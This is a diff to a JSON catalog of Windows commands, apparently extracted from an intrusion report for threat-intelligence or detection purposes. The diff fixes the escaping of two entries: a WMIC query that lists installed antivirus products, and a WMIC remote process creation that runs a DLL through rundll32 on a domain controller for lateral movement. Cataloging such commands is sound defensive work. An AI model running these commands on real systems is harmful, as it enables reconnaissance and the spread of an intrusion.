@@ -85,7 +85,7 @@
   {
    "kind": "command",
    "platform": "windows",
-   "raw": "WMIC /Node:localhost /Namespace:\\\\\\\\root\\\\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List",
+   "raw": "WMIC /Node:localhost /Namespace:\\\\\\\\root\\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List",
    "program": "wmic.exe",
    "section": "Day 2"
   },
@@ -98,7 +98,7 @@
   {
    "kind": "command",
    "platform": "windows",
-   "raw": "WMIC /node:\\\"DC.example.domain\\\" process call create \\\"rundll32 C:\\\\PerfLogs\\\\arti64.dll, StartW\\\"",
+   "raw": "WMIC /node:\"DC.example.domain\" process call create \"rundll32 C:\\PerfLogs\\arti64.dll, StartW\"",
    "program": "wmic.exe",
    "section": "Lateral Movement"
   },
